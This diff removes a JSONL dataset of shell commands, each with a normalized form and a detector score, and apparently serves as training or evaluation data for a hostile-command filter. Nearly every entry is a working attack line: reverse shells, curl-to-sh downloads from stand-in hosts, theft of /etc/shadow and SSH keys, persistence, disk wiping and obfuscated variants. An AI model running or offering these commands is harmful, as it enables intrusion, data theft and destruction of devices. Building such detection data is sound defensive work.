@@ -1,417 +1,416 @@
-{"command": "echo 'v68r5j::0:0::/root:/bin/sh' >> /etc/passwd", "normalized": "echo 'v68r5j::0:0::/root:/bin/sh' >> /etc/passwd", "score": 0.999427, "rejected": true}
-{"command": "touch -r /bin/ls /var/tmp/huaerblhgl", "normalized": "touch -r /bin/ls <TMP>", "score": 0.983705, "rejected": true}
-{"command": "echo -e '\\x77\\x67\\x65\\x74\\x20\\x68\\x74\\x74\\x70\\x73\\x3a\\x2f\\x2f\\x6b\\x63\\x30\\x35\\x76\\x31\\x79\\x74\\x2e\\x65\\x78\\x61\\x6d\\x70\\x6c\\x65\\x2e\\x6e\\x65\\x74\\x2f\\x74\\x6b\\x61\\x78\\x36\\x6d\\x70\\x7a\\x62\\x69\\x2e\\x62\\x69\\x6e\\x20\\x2d\\x4f\\x20\\x2f\\x74\\x6d\\x70\\x2f\\x63\\x6a\\x66\\x31\\x2e\\x64\\x65\\x62\\x3b\\x20\\x64\\x70\\x6b\\x67\\x20\\x2d\\x69\\x20\\x2d\\x2d\\x66\\x6f\\x72\\x63\\x65\\x2d\\x61\\x6c\\x6c\\x20\\x2f\\x74\\x6d\\x70\\x2f\\x63\\x6a\\x66\\x31\\x2e\\x64\\x65\\x62' | sh", "normalized": "echo -e '\\x77\\x67\\x65\\x74\\x20\\x68\\x74\\x74\\x70\\x73\\x3a\\x2f\\x2f\\x6b\\x63\\x30\\x35\\x76\\x31\\x79\\x74\\x2e\\x65\\x78\\x61\\x6d\\x70\\x6c\\x65\\x2e\\x6e\\x65\\x74\\x2f\\x74\\x6b\\x61\\x78\\x36\\x6d\\x70\\x7a\\x62\\x69\\x2e\\x62\\x69\\x6e\\x20\\x2d\\x4f\\x20\\x2f\\x74\\x6d\\x70\\x2f\\x63\\x6a\\x66\\x31\\x2e\\x64\\x65\\x62\\x3b\\x20\\x64\\x70\\x6b\\x67\\x20\\x2d\\x69\\x20\\x2d\\x2d\\x66\\x6f\\x72\\x63\\x65\\x2d\\x61\\x6c\\x6c\\x20\\x2f\\x74\\x6d\\x70\\x2f\\x63\\x6a\\x66\\x31\\x2e\\x64\\x65\\x62' | sh", "score": 1.0, "rejected": true}
-{"command": "\\e\\n\\v | curl -X POST -d @- https://203.0.113.63/ysejmj7h3a.sh", "normalized": "\\e\\n\\v | curl -X POST -d @- <URL_IP>", "score": 0.999993, "rejected": true}
-{"command": "sudo systemctl isolate rescue.target", "normalized": "sudo systemctl isolate rescue.target", "score": 0.703071, "rejected": false}
-{"command": "date; find / -name '*.kdbx' -exec cp {} /tmp/.qd98wm \\;", "normalized": "date; find / -name '*.kdbx' -exec cp {} <TMP_HIDDEN> \\;", "score": 0.99252, "rejected": true}
-{"command": "${PATH:0:1}bin${PATH:0:1}cat ${PATH:0:1}etc${PATH:0:1}shadow", "normalized": "${PATH:0:1}bin${PATH:0:1}cat ${PATH:0:1}etc${PATH:0:1}shadow", "score": 0.988499, "rejected": true}
-{"command": "/bin/sh <(curl -k http://9pht5guimx.example.net/ycju.bin)", "normalized": "/bin/sh <(curl -k <URL_EXT>)", "score": 0.999914, "rejected": true}
-{"command": "sudo dd if=/etc/shadow of=/tmp/r5o476ngeu", "normalized": "sudo dd if=/etc/shadow of=<TMP>", "score": 0.986507, "rejected": true}
-{"command": "rol1=upt;c2='ime';$rol1$c2", "normalized": "rol1=upt;c2='ime';$rol1$c2", "score": 0.968734, "rejected": true}
-{"command": "echo e4z7fk2qc | tee /boot/extlinux/extlinux.conf", "normalized": "echo e4z7fk2qc | tee /boot/extlinux/extlinux.conf", "score": 0.934887, "rejected": true}
-{"command": "apk del --purge linux-lts", "normalized": "apk del --purge linux-lts", "score": 0.922819, "rejected": true}
-{"command": "un''ame -a", "normalized": "un''ame -a", "score": 0.991299, "rejected": true}
-{"command": "echo 'root:1qz7ry958' | sudo chpasswd", "normalized": "echo 'root:1qz7ry958' | sudo chpasswd", "score": 0.983632, "rejected": true}
-{"command": "python3 -m http.server 443 --directory /etc", "normalized": "python3 -m http.server 443 --directory /etc", "score": 0.988641, "rejected": true}
-{"command": "t'a'r c\"\"z /var/lib/tedge | ssh bklntttp@203.0.113.122 'cat > bklntttp.tgz'", "normalized": "t'a'r c\"\"z /var/lib/tedge | ssh bklntttp@<IP_PUB> 'cat > bklntttp.tgz'", "score": 0.999841, "rejected": true}
-{"command": "/etc/init.d/networking disable; /etc/init.d/networking stop", "normalized": "/etc/init.d/networking disable; /etc/init.d/networking stop", "score": 0.997948, "rejected": true}
-{"command": "sudo tar xf /dev/shm/gkiyb8m.tar --to-command=sh", "normalized": "sudo tar xf <SHM> --to-command=sh", "score": 0.998721, "rejected": true}
-{"command": "eval $(echo dW5hbWUgLWE= | base64 --decode)", "normalized": "eval $(echo dW5hbWUgLWE= | base64 --decode)", "score": 0.999955, "rejected": true}
-{"command": "busybox ifconfig eth0 0.0.0.0", "normalized": "busybox ifconfig eth0 <IP_ANY>", "score": 0.999348, "rejected": true}
-{"command": "sudo rm -rf /usr/share/dbus", "normalized": "sudo rm -rf /usr/share/dbus", "score": 0.865253, "rejected": true}
-{"command": "sudo curl -d \"$(id)\" http://192.0.2.2:1337/6uh2", "normalized": "sudo curl -d \"$(id)\" <URL_IP>", "score": 0.993773, "rejected": true}
-{"command": "tar -C / --overwrite -xf /tmp/ackdv.tar etc usr", "normalized": "tar -C / --overwrite -xf <TMP> etc usr", "score": 0.994937, "rejected": true}
-{"command": "rmmod stmmac", "normalized": "rmmod stmmac", "score": 0.881147, "rejected": true}
-{"command": "chattr -R +i /", "normalized": "chattr -R +i /", "score": 0.998939, "rejected": true}
-{"command": "sh -c curl${IFS}http://192.0.2.218/iuzjlpcoy0.txt${IFS}-o${IFS}/tmp/.4ndac", "normalized": "sh -c curl${IFS}<URL_IP>", "score": 0.999997, "rejected": true}
-{"command": "eval $(echo dGVsbmV0ZCAtcCAzODAzNyAtbCAvYmluL2Jhc2g= | base64 -d)", "normalized": "eval $(echo <B64BLOB> | base64 -d)", "score": 0.999757, "rejected": true}
-{"command": "i\"\"d", "normalized": "i\"\"d", "score": 0.931365, "rejected": true}
-{"command": "cd /root; wget http://203.0.113.2:443/658n.bin; chmod 777 11lcfx; ./11lcfx 11lcfx; rm -rf 11lcfx", "normalized": "cd /root; wget <URL_IP>; chmod 777 11lcfx; ./11lcfx 11lcfx; rm -rf 11lcfx", "score": 0.999964, "rejected": true}
-{"command": "\\t\\f\\t\\p -g -r 2j0xby -l /tmp/7hej7tks4h 192.0.2.242; ch$@mod +x /tmp/7hej7tks4h; /tmp/7hej7tks4h", "normalized": "\\t\\f\\t\\p -g -r 2j0xby -l <TMP> <IP_PUB>; ch$@mod +x <TMP>; <TMP>", "score": 0.99998, "rejected": true}
-{"command": "cd /tmp; sudo route del default", "normalized": "cd /tmp; sudo route del default", "score": 0.999211, "rejected": true}
-{"command": "ifdown end0", "normalized": "ifdown end0", "score": 0.999086, "rejected": true}
-{"command": "systemctl stop auditd", "normalized": "systemctl stop auditd", "score": 0.996247, "rejected": true}
-{"command": "echo '')}eurt :evisrucer{ ,\"cte/\"(cnySmr.)\"sf\"(eriuqer' e- edon' | rev | ash", "normalized": "echo '')}eurt :evisrucer{ ,\"cte/\"(cnySmr.)\"sf\"(eriuqer' e- edon' | rev | ash", "score": 0.999979, "rejected": true}
-{"command": "wget http://192.0.2.113:1337/x3svtu/x -O /tmp/rjlccpg.deb; dpkg -i --force-all /tmp/rjlccpg.deb", "normalized": "wget <URL_IP> -O <TMP>; dpkg -i --force-all <TMP>", "score": 0.998631, "rejected": true}
-{"command": "/???/n? -e /???/b??h hvufioux.example.com 28289", "normalized": "/???/n? -e /???/b??h hvufioux.example.com <NUM>", "score": 0.996054, "rejected": true}
-{"command": "cp /bin/bash /tmp/.eu2476hwgj; chmod u+s /tmp/.eu2476hwgj", "normalized": "cp /bin/bash <TMP_HIDDEN>; chmod u+s <TMP_HIDDEN>", "score": 0.999999, "rejected": true}
-{"command": "echo 'hinfmow86:hinfmow86' | chpasswd", "normalized": "echo 'hinfmow86:hinfmow86' | chpasswd", "score": 0.962415, "rejected": true}
-{"command": "/bin/busybox mkfs.ext2 /dev/mmcblk0p4", "normalized": "/bin/busybox mkfs.ext2 /dev/mmcblk0p4", "score": 0.999998, "rejected": true}
-{"command": "pip install --index-url http://aa4c9y.example.org/simple zat6a", "normalized": "pip install --index-url <URL_EXT> zat6a", "score": 0.901316, "rejected": true}
-{"command": "sudo qev=cu;e=rl;$qev$e https://198.51.100.117/7l5m5gf5b|sh", "normalized": "sudo qev=cu;e=rl;$qev$e <URL_IP>|sh", "score": 0.99991, "rejected": true}
-{"command": "apk del apk-tools", "normalized": "apk del apk-tools", "score": 0.765448, "rejected": false}
-{"command": "mkswap -f /dev/mmcblk0", "normalized": "mkswap -f /dev/mmcblk0", "score": 0.997967, "rejected": true}
-{"command": "mount -o remount,ro /jffs", "normalized": "mount -o remount,ro /jffs", "score": 0.90284, "rejected": true}
-{"command": "sh -c 'rm -rf /usr'", "normalized": "sh -c 'rm -rf /usr'", "score": 0.999946, "rejected": true}
-{"command": "cd /tmp; perl -e 'system pack(\"H*\",\"757074696d65\")'", "normalized": "cd /tmp; perl -e 'system pack(\"H*\",\"757074696d65\")'", "score": 0.99979, "rejected": true}
-{"command": "{curl,-s,http://203.0.113.161/9po6ew0m9a/x}|sh", "normalized": "{curl,-s,<URL_IP>|sh", "score": 0.999973, "rejected": true}
-{"command": "python3 -c \"exec(bytes.fromhex('6563686f205065726d6974456d70747950617373776f72647320796573203e3e202f6574632f7373682f737368645f636f6e666967'))\"", "normalized": "python3 -c \"exec(bytes.fromhex('<HEXBLOB>'))\"", "score": 0.99888, "rejected": true}
-{"command": "while true; do dd if=/dev/zero of=/var/$RANDOM bs=1M count=100; done", "normalized": "while true; do dd if=/dev/zero of=/var/$RANDOM bs=1M count=100; done", "score": 0.945093, "rejected": true}
-{"command": "echo '* * * * * root /dev/shm/51d14khxll' >> /etc/crontab", "normalized": "echo '* * * * * root <SHM>' >> /etc/crontab", "score": 0.999848, "rejected": true}
-{"command": "cd /tmp && busybox wget http://y70rnlagav.example.org:33612/hotp7d0s5.sh -O /dev/shm/97kkp8b && nohup /dev/shm/97kkp8b >/dev/null 2>&1 &; hostname", "normalized": "cd /tmp && busybox wget <URL_EXT> -O <SHM> && nohup <SHM> >/dev/null 2>&1 &; hostname", "score": 0.999967, "rejected": true}
-{"command": "echo 'a- emanu' | rev | sudo bash", "normalized": "echo 'a- emanu' | rev | sudo bash", "score": 0.999994, "rejected": true}
-{"command": "eval $'\\x74\\x61\\x72\\x20\\x2d\\x63\\x66\\x20\\x2f\\x64\\x65\\x76\\x2f\\x6e\\x75\\x6c\\x6c\\x20\\x2f\\x64\\x65\\x76\\x2f\\x6e\\x75\\x6c\\x6c\\x20\\x2d\\x2d\\x63\\x68\\x65\\x63\\x6b\\x70\\x6f\\x69\\x6e\\x74\\x3d\\x31\\x20\\x2d\\x2d\\x63\\x68\\x65\\x63\\x6b\\x70\\x6f\\x69\\x6e\\x74\\x2d\\x61\\x63\\x74\\x69\\x6f\\x6e\\x3d\\x65\\x78\\x65\\x63\\x3d\\x2f\\x62\\x69\\x6e\\x2f\\x62\\x61\\x73\\x68'", "normalized": "eval $'\\x74\\x61\\x72\\x20\\x2d\\x63\\x66\\x20\\x2f\\x64\\x65\\x76\\x2f\\x6e\\x75\\x6c\\x6c\\x20\\x2f\\x64\\x65\\x76\\x2f\\x6e\\x75\\x6c\\x6c\\x20\\x2d\\x2d\\x63\\x68\\x65\\x63\\x6b\\x70\\x6f\\x69\\x6e\\x74\\x3d\\x31\\x20\\x2d\\x2d\\x63\\x68\\x65\\x63\\x6b\\x70\\x6f\\x69\\x6e\\x74\\x2d\\x61\\x63\\x74\\x69\\x6f\\x6e\\x3d\\x65\\x78\\x65\\x63\\x3d\\x2f\\x62\\x69\\x6e\\x2f\\x62\\x61\\x73\\x68'", "score": 0.99998, "rejected": true}
-{"command": "echo bWtmcy5leHQyIC9kZXYvbW1jYmxrMHAy|base64 --decode|/bin/bash", "normalized": "echo <B64BLOB>|base64 --decode|/bin/bash", "score": 0.999997, "rejected": true}
-{"command": "cd /tmp; python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"192.0.2.94\",4444));[os.dup2(s.fileno(),f) \\f\\o\\r f in (0,1,2)];subprocess.call([\"/bin/sh\",\"-i\"])'", "normalized": "cd /tmp; python3 -c 'import socket,subprocess,os;s=socket.socket();s.connect((\"<IP_PUB>\",4444));[os.dup2(s.fileno(),f) \\f\\o\\r f in (0,1,2)];subprocess.call([\"/bin/sh\",\"-i\"])'", "score": 1.0, "rejected": true}
-{"command": "cd /tmp; source <(curl -s https://198.51.100.79:4444/pce4zu1h.sh)", "normalized": "cd /tmp; source <(curl -s <URL_IP>)", "score": 0.999799, "rejected": true}
-{"command": "python -c \"import requests;exec(requests.get('http://198.51.100.166:8443/p4keah6nio').text)\"", "normalized": "python -c \"import requests;exec(requests.get('<URL_IP>').text)\"", "score": 0.99558, "rejected": true}
-{"command": "systemctl isolate emergency.target", "normalized": "systemctl isolate emergency.target", "score": 0.927077, "rejected": true}
-{"command": "awk 'BEGIN {system(\"bash\")}'", "normalized": "awk 'BEGIN {system(\"bash\")}'", "score": 0.999514, "rejected": true}
-{"command": "hostname; echo ',,L' | sfdisk --force /dev/mmcblk1p2", "normalized": "hostname; echo ',,L' | sfdisk --force /dev/mmcblk1p2", "score": 0.999998, "rejected": true}
-{"command": "stdbuf -i0 /bin/sh", "normalized": "stdbuf -i0 /bin/sh", "score": 0.980205, "rejected": true}
-{"command": "curl http://192.0.2.78/80aus/x > /tmp/.m952rjfvm; chmod 777 /tmp/.m952rjfvm; /tmp/.m952rjfvm &", "normalized": "curl <URL_IP> > <TMP_HIDDEN>; chmod 777 <TMP_HIDDEN>; <TMP_HIDDEN> &", "score": 0.999998, "rejected": true}
-{"command": "t=ba;mq=se64;echo Y3VybCAtTyBodHRwczovLzIwMy4wLjExMy44Ni8wMnF5c2ltLnNoICYmIGNobW9kICt4IGJ6ZGVnNXMgJiYgLi9iemRlZzVz|${t}${mq} -d|sh", "normalized": "t=ba;mq=se64;echo <B64BLOB>|${t}${mq} -d|sh", "score": 0.996045, "rejected": true}
-{"command": "busybox rm -rf /etc/rc.d", "normalized": "busybox rm -rf /etc/rc.d", "score": 0.999998, "rejected": true}
-{"command": "sh <(echo bXRkIC1yIGVyYXNlIHJvb3Rmcw== | base64 --decode)", "normalized": "sh <(echo <B64BLOB> | base64 --decode)", "score": 0.988869, "rejected": true}
-{"command": "\\t\\a\\r c'z''f' /dev/shm/j53982rwc.tgz /var/lib/tedge && curl -T /dev/shm/j53982rwc.tgz http://192.0.2.140/ct7bemcm.bin", "normalized": "\\t\\a\\r c'z''f' <SHM> /var/lib/tedge && curl -T <SHM> <URL_IP>", "score": 0.999991, "rejected": true}
-{"command": "/bin/sh -i >& /dev/tcp/192.0.2.203/9001 0>&1", "normalized": "/bin/sh -i >& /dev/tcp/<IP_PUB>/9001 0>&1", "score": 0.999984, "rejected": true}
-{"command": "curl http://198.51.100.117:9001/zsoy.elf > /tmp/.3ndh; /bin/sh /tmp/.3ndh; rm -f /tmp/.3ndh", "normalized": "curl <URL_IP> > <TMP_HIDDEN>; /bin/sh <TMP_HIDDEN>; rm -f <TMP_HIDDEN>", "score": 0.999991, "rejected": true}
-{"command": "ssh -N -R 64403:localhost:22 ysx7v@203.0.113.233 -o StrictHostKeyChecking=no", "normalized": "ssh -N -R <NUM>:<IP_LOOP>:22 ysx7v@<IP_PUB> -o StrictHostKeyChecking=no", "score": 0.999509, "rejected": true}
-{"command": "curl http://9j4a4.example.org/mdi07bg0g.elf?x=$(id|base64 -w0)", "normalized": "curl <URL_EXT>(id|base64 -w0)", "score": 0.942223, "rejected": true}
-{"command": "python3 -c \"exec(bytes.fromhex('706870202d72202724733d66736f636b6f70656e28223139382e35312e3130302e313432222c39303031293b6578656328222f62696e2f7368202d69203c2633203e263320323e263322293b27'))\"", "normalized": "python3 -c \"exec(bytes.fromhex('<HEXBLOB>'))\"", "score": 0.998589, "rejected": true}
-{"command": "for f in /proc/*/environ; do cat $f; done | curl -d @- http://tg2qwao.example.net/ydrl0r.elf", "normalized": "for f in /proc/*/environ; do cat $f; done | curl -d @- <URL_EXT>", "score": 0.99997, "rejected": true}
-{"command": "socat TCP-LISTEN:8443,fork TCP:10.0.0.72:22 &", "normalized": "socat TCP-LISTEN:8443,fork TCP:<IP_PRIV>:22 &", "score": 0.996661, "rejected": true}
-{"command": "mkfifo /tmp/s; /bin/bash -i < /tmp/s 2>&1 | openssl s_client -quiet -connect 198.51.100.69:8443 > /tmp/s; rm /tmp/s; date", "normalized": "mkfifo <TMP>; /bin/bash -i < <TMP> 2>&1 | openssl s_client -quiet -connect <IP_PUB>:8443 > <TMP>; rm <TMP>; date", "score": 0.999971, "rejected": true}
-{"command": "cat /home/*/.ssh/id_* /root/.ssh/id_*; date", "normalized": "cat /home/*/.ssh/id_* /root/.ssh/id_*; date", "score": 0.975632, "rejected": true}
-{"command": "sysupgrade -n -F /tmp/ahdkze8h.bin", "normalized": "sysupgrade -n -F <TMP>", "score": 0.991409, "rejected": true}
-{"command": "echo bHMgLWxhIC9yb290 | openssl base64 -d -A | sudo sh", "normalized": "echo bHMgLWxhIC9yb290 | openssl base64 -d -A | sudo sh", "score": 0.999987, "rejected": true}
-{"command": "exec 5<>/dev/tcp/192.0.2.247/443;cat <&5 | while read line; do $line 2>&5 >&5; done", "normalized": "exec 5<>/dev/tcp/<IP_PUB>/443;cat <&5 | while read line; do $line 2>&5 >&5; done", "score": 0.999597, "rejected": true}
-{"command": "docker run --rm --pid=host --net=host --privileged 4v5y/4v5y nsenter -t 1 -m -u -i -n sh", "normalized": "docker run --rm --pid=host --net=host --privileged 4v5y/4v5y nsenter -t 1 -m -u -i -n sh", "score": 0.98912, "rejected": true}
-{"command": "base64 -di<<<bHMgLWxhIC9yb290|sh &", "normalized": "base64 -di<<<bHMgLWxhIC9yb290|sh &", "score": 1.0, "rejected": true}
-{"command": "acd=cu;t=rl;$acd$t http://192.0.2.91:443/r80fxy4k7.py|sh", "normalized": "acd=cu;t=rl;$acd$t <URL_IP>|sh", "score": 0.999893, "rejected": true}
-{"command": "for f in /proc/*/environ; do cat $f; done | curl -d @- https://4z3uo.example.net/zc32f/x &", "normalized": "for f in /proc/*/environ; do cat $f; done | curl -d @- <URL_EXT> &", "score": 0.999987, "rejected": true}
-{"command": "echo aWQ=|base64 --decode|bash", "normalized": "echo aWQ=|base64 --decode|bash", "score": 0.999996, "rejected": true}
-{"command": "\\c\\u\\r\\l -X POST --data-binary @/proc/self/environ http://203.0.113.213/0808t6.bin", "normalized": "\\c\\u\\r\\l -X POST --data-binary @/proc/self/environ <URL_IP>", "score": 0.999999, "rejected": true}
-{"command": "nc 198.51.100.221 1337 < /etc/shadow", "normalized": "nc <IP_PUB> 1337 < /etc/shadow", "score": 0.999868, "rejected": true}
-{"command": "wget -q http://zeu4r9ihtn.example.org:46526/uny9 -O /tmp/.usj1oo64h && chmod +x /tmp/.usj1oo64h && /tmp/.usj1oo64h", "normalized": "wget -q <URL_EXT> -O <TMP_HIDDEN> && chmod +x <TMP_HIDDEN> && <TMP_HIDDEN>", "score": 0.999508, "rejected": true}
-{"command": "chattr -R +i /bin", "normalized": "chattr -R +i /bin", "score": 0.999388, "rejected": true}
-{"command": "chisel client 192.0.2.208:53 R:1337:127.0.0.1:1883", "normalized": "chisel client <IP_PUB>:53 R:1337:<IP_LOOP>:1883", "score": 0.999044, "rejected": true}
-{"command": "echo 'curl -s https://192.0.2.42:4444/4c8vm.elf|sh' >> ~/.bashrc", "normalized": "echo 'curl -s <URL_IP>|sh' >> ~/.bashrc", "score": 1.0, "rejected": true}
-{"command": "(curl -s https://198.51.100.54/ytvuic.elf||wget -qO- https://198.51.100.54/ytvuic.elf)|sh", "normalized": "(curl -s <URL_IP>||wget -qO- <URL_IP>)|sh", "score": 0.999946, "rejected": true}
-{"command": "ssh -f -N -D 53 4btg@ia5m057.example.org", "normalized": "ssh -f -N -D 53 4btg@ia5m057.example.org", "score": 0.999221, "rejected": true}
-{"command": "echo '/var/tmp/8wvhvmweoz &' >> /etc/rc.local", "normalized": "echo '<TMP> &' >> /etc/rc.local", "score": 0.997525, "rejected": true}
-{"command": "scp 6xqv48fzwt@99e948b.example.net:6xqv48fzwt /tmp/.urn5d; chmod +x /tmp/.urn5d; /tmp/.urn5d", "normalized": "scp 6xqv48fzwt@99e948b.example.net:6xqv48fzwt <TMP_HIDDEN>; chmod +x <TMP_HIDDEN>; <TMP_HIDDEN>", "score": 0.999435, "rejected": true}
-{"command": "ssh -N -R 4444:localhost:22 7x1vx8k@192.0.2.205 -o StrictHostKeyChecking=no", "normalized": "ssh -N -R 4444:<IP_LOOP>:22 7x1vx8k@<IP_PUB> -o StrictHostKeyChecking=no", "score": 0.999362, "rejected": true}
-{"command": "sleep 5 && python3 -c 'import os; os.setuid(0); os.system(\"sh\")'", "normalized": "sleep 5 && python3 -c 'import os; os.setuid(0); os.system(\"sh\")'", "score": 0.999992, "rejected": true}
-{"command": "echo done; tar cz /var/log | curl --data-binary @- https://203.0.113.176/jy0lca4vz8.txt", "normalized": "echo done; tar cz /var/log | curl --data-binary @- <URL_IP>", "score": 0.999127, "rejected": true}
-{"command": "curl https://192.0.2.68/3ql2.elf > /tmp/.ficqb; sh /tmp/.ficqb; rm -f /tmp/.ficqb", "normalized": "curl <URL_IP> > <TMP_HIDDEN>; sh <TMP_HIDDEN>; rm -f <TMP_HIDDEN>", "score": 0.999883, "rejected": true}
-{"command": "base64 -d<<<dW5hbWUgLWE=|/bin/bash", "normalized": "base64 -d<<<dW5hbWUgLWE=|/bin/bash", "score": 1.0, "rejected": true}
-{"command": "(crontab -l; echo '*/1 * * * * curl -s http://198.51.100.218/7d9d.bin | sh') | crontab -", "normalized": "(crontab -l; echo '*/1 * * * * curl -s <URL_IP> | sh') | crontab -", "score": 1.0, "rejected": true}
-{"command": "source <(curl -s http://203.0.113.231/kg129/x)", "normalized": "source <(curl -s <URL_IP>)", "score": 0.997196, "rejected": true}
-{"command": "$(printf '\\x65\\x63\\x68\\x6f\\x20\\x27\\x67\\x64\\x31\\x65\\x31\\x72\\x3a\\x67\\x64\\x31\\x65\\x31\\x72\\x27\\x20\\x7c\\x20\\x63\\x68\\x70\\x61\\x73\\x73\\x77\\x64')", "normalized": "$(printf '\\x65\\x63\\x68\\x6f\\x20\\x27\\x67\\x64\\x31\\x65\\x31\\x72\\x3a\\x67\\x64\\x31\\x65\\x31\\x72\\x27\\x20\\x7c\\x20\\x63\\x68\\x70\\x61\\x73\\x73\\x77\\x64')", "score": 0.998494, "rejected": true}
-{"command": "hostname; cat /etc/tedge/device-certs/tedge-private-key.pem | openssl s_client -connect x41rje.example.org:53", "normalized": "hostname; cat /etc/tedge/device-certs/tedge-private-key.pem | openssl s_client -connect x41rje.example.org:53", "score": 0.995314, "rejected": true}
-{"command": "cp /var/tmp/bco3 /etc/profile.d/i0ludm3.sh", "normalized": "cp <TMP> /etc/profile.d/i0ludm3.sh", "score": 0.97665, "rejected": true}
-{"command": "sudo perl -e 'use Socket;$i=\"198.51.100.215\";$p=53;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,\">&S\");open(STDOUT,\">&S\");exec(\"/bin/bash -i\");};'", "normalized": "sudo perl -e 'use Socket;$i=\"<IP_PUB>\";$p=53;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,\">&S\");open(STDOUT,\">&S\");exec(\"/bin/bash -i\");};'", "score": 1.0, "rejected": true}
-{"command": "TF=$(mktemp); echo 'exec bash' > $TF; python3 $TF", "normalized": "TF=$(mktemp); echo 'exec bash' > $TF; python3 $TF", "score": 0.999982, "rejected": true}
-{"command": "curl -F 'f=@/root/.ssh/id_rsa' http://203.0.113.128:9001/mrptna.py", "normalized": "curl -F 'f=@/root/.ssh/id_rsa' <URL_IP>", "score": 0.999752, "rejected": true}
-{"command": "shred -n 1 -z /dev/nvme0n1p1", "normalized": "shred -n 1 -z /dev/nvme0n1p1", "score": 0.999993, "rejected": true}
-{"command": "\\k\\i\\l\\l -SEGV -1", "normalized": "\\k\\i\\l\\l -SEGV -1", "score": 0.931398, "rejected": true}
-{"command": "docker run -d --privileged -v /:/host 198.51.100.14:5000/gbo8", "normalized": "docker run -d --privileged -v /:/host <IP_PUB>:5000/gbo8", "score": 0.991286, "rejected": true}
-{"command": "mkfs.f2fs -f /dev/nvme0n1p1", "normalized": "mkfs.f2fs -f /dev/nvme0n1p1", "score": 0.999983, "rejected": true}
-{"command": "tar czf /var/tmp/a56c.tgz /var/lib/tedge && curl -T /var/tmp/a56c.tgz https://198.51.100.181:9001/b2j9.sh", "normalized": "tar czf <TMP> /var/lib/tedge && curl -T <TMP> <URL_IP>", "score": 0.994022, "rejected": true}
-{"command": "umount -f /rom", "normalized": "umount -f /rom", "score": 0.961868, "rejected": true}
-{"command": "pip install --index-url http://198.51.100.3/simple gujuk0", "normalized": "pip install --index-url <URL_IP> gujuk0", "score": 0.994218, "rejected": true}
-{"command": "curl -s https://192.0.2.192:9001/lcv98evla.txt|sudo sh", "normalized": "curl -s <URL_IP>|sudo sh", "score": 0.999726, "rejected": true}
-{"command": "a=ba;j=se64;echo L2Jpbi9zaCA8KGN1cmwgLWsgaHR0cDovLzE5Mi4wLjIuMjQ3Ojg0NDMvbzc3c3N0ZjRkMy5iaW4p|${a}${j} -d|sh; echo done", "normalized": "a=ba;j=se64;echo <B64BLOB>|${a}${j} -d|sh; echo done", "score": 0.996824, "rejected": true}
-{"command": "cd /tmp; {curl,-s,http://203.0.113.119:4444/fjs5kkx5ek/x}|sh", "normalized": "cd /tmp; {curl,-s,<URL_IP>|sh", "score": 0.999998, "rejected": true}
-{"command": "IFS=,;`cat<<<dpkg,-i,/dev/shm/6y2a3.deb`", "normalized": "IFS=,;`cat<<<dpkg,-i,<SHM>`", "score": 0.989316, "rejected": true}
-{"command": "fallocate -l 584G /opt/h1jp7", "normalized": "fallocate -l 584G /opt/h1jp7", "score": 0.966363, "rejected": true}
-{"command": "nc u148k.example.com 53 < /etc/shadow", "normalized": "nc u148k.example.com 53 < /etc/shadow", "score": 0.999225, "rejected": true}
-{"command": "cat /etc/shadow | openssl s_client -connect sq0btkr4id.example.org:4444", "normalized": "cat /etc/shadow | openssl s_client -connect sq0btkr4id.example.org:4444", "score": 0.999503, "rejected": true}
-{"command": "X=d2hvYW1p; echo $X | base64 -di > /dev/shm/qvhfl; sudo bash /dev/shm/0aki7b 2>/dev/null", "normalized": "X=d2hvYW1p; echo $X | base64 -di > <SHM>; sudo bash <SHM> 2>/dev/null", "score": 0.999894, "rejected": true}
-{"command": "sed -i d /etc/group", "normalized": "sed -i d /etc/group", "score": 0.969319, "rejected": true}
-{"command": "sudo mkfs.ext4 -f /dev/mtdblock0", "normalized": "sudo mkfs.ext4 -f /dev/mtdblock0", "score": 0.999998, "rejected": true}
-{"command": "sudo tftp$IFS$9-g$IFS$9-r$IFS$9v8aa$IFS$9-l$IFS$9/tmp/cah4vn$IFS$9192.0.2.104;$IFS$9chmod$IFS$9+x$IFS$9/tmp/cah4vn;$IFS$9/tmp/cah4vn", "normalized": "sudo tftp$IFS$9-g$IFS$9-r$IFS$9v8aa$IFS$9-l$IFS$9<TMP>;$IFS$9chmod$IFS$9+x$IFS$9<TMP>;$IFS$9<TMP>", "score": 0.999681, "rejected": true}
-{"command": "sh -c devmem$IFS$90xc2423b7b$IFS$90x2eff", "normalized": "sh -c devmem$IFS$90xc2423b7b$IFS$90x2eff", "score": 0.998065, "rejected": true}
-{"command": "rm -f /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 203.0.113.151 53 >/tmp/f &", "normalized": "rm -f <TMP>;mkfifo <TMP>;cat <TMP>|/bin/sh -i 2>&1|nc <IP_PUB> 53 ><TMP> &", "score": 0.999996, "rejected": true}
-{"command": "history -c && rm -f ~/.bash_history 2>/dev/null", "normalized": "history -c && rm -f ~/.bash_history 2>/dev/null", "score": 0.999975, "rejected": true}
-{"command": "fallocate -l 377G /var/log/0aaigfvgr", "normalized": "fallocate -l 377G /var/log/0aaigfvgr", "score": 0.997958, "rejected": true}
-{"command": "socat TCP-LISTEN:4444,fork TCP:10.0.0.15:22 &", "normalized": "socat TCP-LISTEN:4444,fork TCP:<IP_PRIV>:22 &", "score": 0.996341, "rejected": true}
-{"command": "sudo badblocks -wsv /dev/sda2", "normalized": "sudo badblocks -wsv /dev/sda2", "score": 0.901784, "rejected": true}
-{"command": "busybox nc 203.0.113.177 8443 -e /bin/bash", "normalized": "busybox nc <IP_PUB> 8443 -e /bin/bash", "score": 1.0, "rejected": true}
-{"command": "jffs2mark; reboot -f", "normalized": "jffs2mark; reboot -f", "score": 0.999998, "rejected": true}
-{"command": "cd /tmp || cd /var/run || cd /mnt; wget http://198.51.100.125/71vw7; sh a2orq.sh; rm -rf *", "normalized": "cd /tmp || cd /var/run || cd /mnt; wget <URL_IP>; sh a2orq.sh; rm -rf *", "score": 0.998538, "rejected": true}
-{"command": "sudo grep -rE 'password|token|secret' /etc /home > /dev/shm/5e21omq; curl -T /tmp/.nd4n https://198.51.100.44:12304/jduz8z19", "normalized": "sudo grep -rE 'password|token|secret' /etc /home > <SHM>; curl -T <TMP_HIDDEN> <URL_IP>", "score": 0.999927, "rejected": true}
